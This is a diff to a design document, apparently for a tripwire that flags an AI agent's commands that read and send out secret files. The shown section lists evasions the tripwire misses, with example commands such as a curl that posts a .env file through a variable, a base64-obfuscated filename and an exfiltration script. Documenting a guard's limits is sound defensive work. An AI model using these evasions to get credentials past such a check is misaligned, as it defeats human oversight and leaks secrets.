@@ -105,7 +105,10 @@ One call can match both: the block wins.
 
 ## 5. Evasions it won't catch
 
-A tripwire, not a sandbox. Documented, with a test each, as in M18 §2.7:
+A tripwire, not a sandbox. Documented, with a test each, as in M18 §2.7. Since
+[M33](M33-following-the-file.md), the first, second and fourth are caught in the common cases:
+a variable set in the same command, a script the agent wrote in the same session, and a copy
+made in the same session.
 - the path built at run time: `f=.env; curl -d @$f …`, `$(echo LmVudg== | base64 -d)`;
 - a script on disk that opens the file: `python exfil.py`;
 - a program not in §3's list (a custom binary, `psql`'s `\copy`, `git push` to a repo the
